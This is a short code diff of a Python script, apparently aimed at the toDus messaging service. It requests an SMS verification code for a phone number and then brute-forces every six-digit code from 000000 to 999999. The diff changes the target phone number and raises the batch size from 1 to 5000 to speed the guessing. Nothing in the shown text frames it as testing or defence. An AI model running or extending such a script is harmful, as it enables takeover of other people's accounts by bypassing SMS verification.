@@ -6,13 +6,13 @@ from todus import AuthClient
 auth = AuthClient()
 ct = str(uuid.uuid4())          # mismo token en reserve y register
 
-phone = "50321300"
+phone = "53073496"
 
 print("Solicitando SMS...", flush=True)
 auth.reserve(phone, client_token=ct)
 print("SMS solicitado. Iniciando brute force 000000 → 999999...", flush=True)
 
-LOTE = 1
+LOTE = 5000
 TOTAL = 1_000_000               # 000000 .. 999999
 
 
